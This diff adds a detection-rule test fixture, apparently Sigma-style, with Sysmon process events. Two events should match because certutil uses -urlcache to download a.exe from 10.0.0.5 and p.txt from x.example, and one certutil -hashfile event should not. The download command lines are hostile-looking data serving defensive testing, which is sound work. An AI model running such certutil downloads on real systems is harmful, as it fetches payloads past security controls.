@@ -1,0 +1,17 @@
+match:
+- Channel: Microsoft-Windows-Sysmon/Operational
+  EventID: 1
+  Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil.exe -urlcache -split -f http://10.0.0.5/a.exe a.exe
+  ParentImage: C:\Windows\explorer.exe
+- Channel: Microsoft-Windows-Sysmon/Operational
+  EventID: 1
+  Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil /urlcache /f https://x.example/p.txt
+  ParentImage: C:\Windows\explorer.exe
+nomatch:
+- Channel: Microsoft-Windows-Sysmon/Operational
+  EventID: 1
+  Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil -hashfile a.exe SHA256
+  ParentImage: C:\Windows\explorer.exe
